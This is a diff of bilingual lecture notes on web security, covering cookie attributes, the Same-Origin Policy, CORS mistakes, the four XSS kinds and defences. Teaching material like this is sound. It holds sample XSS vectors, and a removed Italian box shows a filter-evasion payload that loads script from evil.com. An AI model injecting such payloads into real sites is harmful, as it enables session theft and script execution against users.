@@ -132,17 +132,16 @@ Log in once (`POST` the credentials), receive a **session cookie**, then **ride 
 > Per questo l'attaccante vuole il cookie, e per questo esistono gli attributi qui sotto.
 
 #### Cookie attributes for security
+
 ```http
 Set-Cookie: __Host-sid=4f2a9c; Secure; HttpOnly; SameSite=Lax; Path=/
 ```
 
-- **`Secure`** → only sent over **HTTPS** (no leak to a network attacker)
-- **`HttpOnly`** → **not readable from JavaScript**
-    - XSS cannot simply **steal** the cookie (but can still **act as the user** inside the page)
-- **`SameSite`** → is the cookie sent on **cross-site** requests? (CSRF, next lecture)
-- **scope** → a cookie for `example.com` is also sent to **all its subdomains**
-    - cookies are **looser than the SOP**: no port separation, and subdomains can set cookies for the parent
-- **prefix `__Host-`** → the browser enforces `Secure`, no `Domain`, `Path=/` (cookie **locked to one host**)
+- `Secure` → only sent over **HTTPS** (no leak to a network attacker)
+- `HttpOnly` → **not readable from JavaScript** (XSS cannot simply steal the cookie but can still act as the user inside the page)
+- `SameSite` → is the cookie sent on **cross-site** requests? (CSRF, next lecture)
+- scope → a cookie for `example.com` is also sent to **all its subdomains** (cookies are looser than the SOP; no port separation, and subdomains can set cookies for the parent)
+- prefix `__Host-` → the browser enforces `Secure`, no `Domain`, `Path=/` (cookie **locked to one host**)
 
 > [!info] Capiamo
 > ![[bangdesk.gif]]
@@ -171,7 +170,6 @@ Set-Cookie: __Host-sid=4f2a9c; Secure; HttpOnly; SameSite=Lax; Path=/
 
 ---
 ## The Same-Origin Policy
-### Isolating sites from each other
 Modern pages **embed content from many parties**: ads, social widgets, analytics, fonts, maps, ...
 
 Without isolation, **any embedded script** could read your webmail or bank page, so the browser needs a rule for **what may access what**: the **Same-Origin Policy**.
@@ -183,7 +181,7 @@ Two URLs share an origin **iff** their **protocol**, **host** and **port** all m
 
 **Cross-origin reads** (e.g. a script reading another frame's DOM or cookies) are **blocked**. SOP is the **foundation of browser security**: most web attacks are about **bypassing it**.
 
-> [!example] SOP quiz Which of these can `http://www.foo.com/dir/page.html` access?
+> [!question] SOP quiz Which of these can `http://www.foo.com/dir/page.html` access?
 > 
 > |URL|Same origin?|Why|
 > |---|---|---|
@@ -192,9 +190,11 @@ Two URLs share an origin **iff** their **protocol**, **host** and **port** all m
 > |`http://foo.com/dir/page.html`|✗|different **host** (`foo.com` ≠ `www.foo.com`)|
 > |`http://www.foo.com:81/index.html`|✗|different **port**|
 
-> [!example] SOP in action A script on `http://kittenpics.org` **cannot** read your `https://mail.google.com` session: different origin, access denied.
+> [!tldr]
+> SOP in action A script on `http://kittenpics.org` **cannot** read your `https://mail.google.com` session: different origin, access denied.
 
-> [!warning] SOP mainly restricts **reading**: a page can still **send** requests (forms, images) cross-origin. It just can't read the response.
+> [!warning]
+> SOP mainly restricts **reading**: a page can still **send** requests (forms, images) cross-origin. It just can't read the response.
 
 > [!info] Capiamo
 > ![[bangdesk.gif]]
@@ -213,7 +213,7 @@ Two URLs share an origin **iff** their **protocol**, **host** and **port** all m
 ### CORS
 There's a **legitimate need** to relax the SOP: `app.example.com` reads data from `api.example.com` (different host, so different origin).
 
-**CORS** (_Cross-Origin Resource Sharing_) → the server **opts in** to cross-origin reads via **response headers**:
+**CORS** (_Cross-Origin Resource Sharing_) → the server **opts in** to cross-origin reads via **response headers**, and the browser is in charge of reading the header and satisfy/not satisfy the request depending on the response of the server (i.e. let the `Origin` read data from `app.example.com`):
 - request: `Origin: https://app.example.com`
 - response: `Access-Control-Allow-Origin: https://app.example.com`
 - **with cookies** only if also `Access-Control-Allow-Credentials: true` (**never** together with `*`)
@@ -222,9 +222,11 @@ There's a **legitimate need** to relax the SOP: `app.example.com` reads data fro
 - **any site** the victim visits can read the victim's data from the API: **SOP disabled**
 - similar: trusting `null`, or **sloppy origin regexes** (`example.com.evil.net`)
 
-> [!warning] CORS controls **who may read the responses**; the requests are **still sent** (→ CSRF).
+> [!warning]
+> CORS controls **who may read the responses**; the requests are **still sent** (→ CSRF).
 
-> [!info] Capiamo ![[bangdesk.gif]]
+> [!info] Capiamo
+> ![[bangdesk.gif]]
 > 
 > Lo sviluppatore pigro vuole che "funzioni con tutti i frontend" e scrive:
 > 
@@ -248,13 +250,11 @@ There's a **legitimate need** to relax the SOP: `app.example.com` reads data fro
 
 ---
 ## Cross-Site Scripting (XSS)
-**XSS** happens when **attacker-controlled input** contains **code** that the browser **interprets and executes**:
-- the injected script runs **in the victim page's origin**
-- so it **bypasses SOP**: it is treated as **trusted code of that site**
+**XSS** happens when **attacker-controlled input** contains **code** that the browser **interprets and executes**. The injected script runs in the victim page's origin, so it *bypasses SOP*: it is treated as trusted code of that site
 
-It's a **code-injection** vulnerability: the attacker injects markup/script into the **application's output**.
+It's a **code-injection** vulnerability: the attacker injects markup/script into the application's output.
 
-Consequences: **steal cookies/sessions**, **rewrite the page**, **keylog**, **make requests as the user**.
+Consequences: *steal cookies/sessions*, *rewrite the page*, *keylog*, *make requests as the user*.
 
 > [!example] Reflected XSS A page greets the user with a name taken from the URL:
 > 
@@ -296,13 +296,13 @@ Consequences: **steal cookies/sessions**, **rewrite the page**, **keylog**, **ma
 
 Vectors are **not only `<script>` tags**:
 - full script tag → `Hello <script>alert(1)</script>`
-- HTML **event attributes** → `<img src=x onerror=alert(1)>`
+- HTML event attributes → `<img src=x onerror=alert(1)>`
 - `javascript:` URLs, `<svg onload=...>`, style expressions, ...
 
-There are **many encodings and vectors** (the "XSS filter evasion" zoo), so blocking `<script>` is far from enough.
+There are many encodings and vectors (the "XSS filter evasion" zoo), so blocking `<script>` is far from enough.
 
 ### The four flavors of XSS
-XSS varies along **two axes**:
+XSS varies along two axes:
 - **reflected** vs **persistent** → is the payload echoed **immediately**, or **stored**?
 - **server-side** vs **client-side** → does the **server** inject it, or does **JavaScript in the browser**?
 
@@ -326,7 +326,7 @@ Attack sequence:
 
 Common in **search fields** and **custom 404 pages** ("`No results for _<your query>_`", "`Page _<path>_ not found`").
 
-**No persistent change**: the victim must visit the malicious link.
+No persistent change: the victim must visit the malicious link.
 
 #### Persistent server-side XSS
 The payload is **stored on the server** (e.g. in a database), then **served to visitors**:
@@ -362,7 +362,8 @@ Sequence: the attacker puts a payload in the fragment, the victim's JS reads it 
 - `eval`, `setTimeout`, `setInterval` **with strings**
 - in general, **any DOM API that turns a string into markup or code**
 
-> [!info] Capiamo ![[bangdesk.gif]]
+> [!info] Capiamo 
+> ![[bangdesk.gif]]
 > 
 > Pagina vulnerabile (il server è innocente, restituisce sempre lo stesso HTML statico):
 > 
@@ -398,7 +399,7 @@ Attack sequence:
 2. crafts a payload that **persists** in the victim's storage
 3. the victim is affected **on every visit**, as the stored payload is retrieved and executed
 
-**Cause**: JS can both **write to the DOM** (`document.write`, `innerHTML`) and **read persistent storage**.
+Cause: JS can both write to the DOM (`document.write`, `innerHTML`) and read persistent storage.
 
 > [!info] Capiamo
 > ![[bangdesk.gif]]
@@ -417,27 +418,19 @@ Attack sequence:
 > A differenza del persistent server-side, colpisce **un solo utente** (lo storage è del suo browser), ma in modo persistente e invisibile al server.
 
 > [!tldr] XSS summary
-> 
-> - **reflected** → the victim must **visit a malicious link**, no persistent change
->     - **server-side** → the payload **appears in the server logs**
->     - **client-side** → **not visible** in the server logs (the fragment never reaches the server)
-> - **persistent** → **stored once**, **triggered repeatedly**
->     - **server-side** → **every user** affected on every visit
->     - **client-side** → **a single user** affected on every visit
+> ![[Pasted image 20261208104714.png]]
 
 ---
-
 ## Countermeasures
-- **use safe frameworks** → **auto-escaping templates** (React, Angular, Jinja, ...)
-    - XSS reappears at the **escape hatches**: `dangerouslySetInnerHTML`, `|safe`, `innerHTML`
-- **filter or encode untrusted data** when it enters or leaves the application
-    - **context-aware output encoding** is the **key defense** (HTML, attribute, JS and URL contexts differ)
-- if you **must accept HTML** (rich-text comments) → use a **vetted sanitizer** (e.g. **DOMPurify**), **never your own**
+- **use safe frameworks** → *auto-escaping templates* (React, Angular, Jinja, ...); but XSS reappears at the *escape hatches*: `dangerouslySetInnerHTML`, `|safe`, `innerHTML`
+- **filter or encode untrusted data** when it enters or leaves the application; context-aware *output encoding* is the key defense (HTML, attribute, JS and URL contexts differ)
+- if you **must accept HTML** (rich-text comments) → use a *vetted sanitizer* (e.g. DOMPurify), never your own
 - **limit the damage** → `HttpOnly` session cookies
 - **security testing** → search for known XSS patterns, automated scanners
-- **defense in depth** → **CSP** and **Trusted Types** as further layers (next lecture)
+- **defense in depth** → *CSP*  (restricting the resources - such as scripts and images - that a page can load and restricting whether a page can be framed by other pages) and *Trusted Types* as further layers (next lecture)
 
-> [!info] Capiamo ![[bangdesk.gif]]
+> [!info] Capiamo
+> ![[bangdesk.gif]]
 > 
 > Perché "context-aware"? Perché lo stesso dato va neutralizzato in modo diverso a seconda di **dove** finisce:
 > 
@@ -454,7 +447,7 @@ Attack sequence:
 
 ### Input sanitization is hard
 **Sanitization** neutralizes dangerous characters (removes or escapes HTML tags, etc.), but **removing** unwanted input is tricky:
-- suppose a filter **removes** `<script`
+- suppose a filter removes `<script`
 - input `<scr<scriptipt src=...>` → after one pass: `<script src=...>`
 - the naive filter **re-creates the payload**!
 
@@ -465,24 +458,7 @@ OWASP recommendation:
 - **encode output** for the **correct context**
 - use a **well-tested library**, not hand-rolled filters
 
-> [!info] Capiamo
-> ![[bangdesk.gif]]
-> 
-> ```
-> input:   <scr<scriptipt src=//evil.com/x.js>
->              └──┬──┘
->          il filtro rimuove questo "<script"
-> output:  <script src=//evil.com/x.js>
-> ```
-> 
-> Il filtro ha "unito" i due pezzi `<scr` e `ipt` creando proprio il tag che voleva bloccare.
-> 
-> Anche applicando il filtro in loop finché non cambia più nulla, resta il problema di fondo della **blocklist**: devi elencare **tutto** ciò che è pericoloso (`<script`, `onerror`, `onload`, `javascript:`, `<svg`, encoding alternativi, maiuscole/minuscole, ...) e ti basta dimenticarne **uno**.
-> 
-> L'**allow-list** ribalta il problema: decidi cosa è **permesso** (es. solo `<b>`, `<i>`, `<a href="https://...">`) e scarti tutto il resto. È quello che fa DOMPurify, che in più parsa l'HTML come un browser invece di cercare stringhe.
-
 ---
-
 ## Web security, in a glimpse
 
 |Concept|Key idea|Main pitfall|
@@ -500,12 +476,12 @@ OWASP recommendation:
 |Persistent client-side|page JS (storage → sink)|**one** user, on every visit|no|
 
 Take-home messages:
-- the web stack is **HTTP + cookies + URLs + HTML + JavaScript**; cookies add state and are **sent automatically**
-    - protect session cookies: **`__Host-`**, **`Secure`**, **`HttpOnly`**, explicit **`SameSite`**
-- the **Same-Origin Policy** isolates origins (**protocol + host + port**); most web attacks **bypass it**
-    - **CORS** lets servers relax it; **reflecting arbitrary origins with credentials disables it**
-- **XSS** injects script that runs **in the victim's origin**, defeating SOP
-    - four flavors: **reflected/persistent × server-/client-side**
-    - client-side XSS abuses **DOM sinks** (`innerHTML`, `document.write`, `eval`) and the **URL fragment**
-- defenses: **context-aware output encoding**, **safe frameworks**, **vetted sanitizers**; **CSP** as defense in depth
-- input filtering by **blocklist** is fragile (the `<scr<scriptipt...>` trick)
+- the web stack is HTTP + cookies + URLs + HTML + JavaScript; cookies add state and are sent automatically
+    - protect session cookies: `__Host-`, `Secure`, `HttpOnly`, explicit `SameSite`
+- the *Same-Origin Policy* isolates origins (*protocol + host + port*); most web attacks bypass it
+    - CORS lets servers relax it; reflecting arbitrary origins with credentials disables it
+- XSS injects script that runs in the victim's origin, defeating SOP
+    - four flavors: reflected/persistent × server-/client-side
+    - client-side XSS abuses DOM sinks (`innerHTML`, `document.write`, `eval`) and the URL fragment
+- defenses: context-aware output encoding, safe frameworks, vetted sanitizers; CSP as defense in depth
+- input filtering by blocklist is fragile (the `<scr<scriptipt...>` trick)
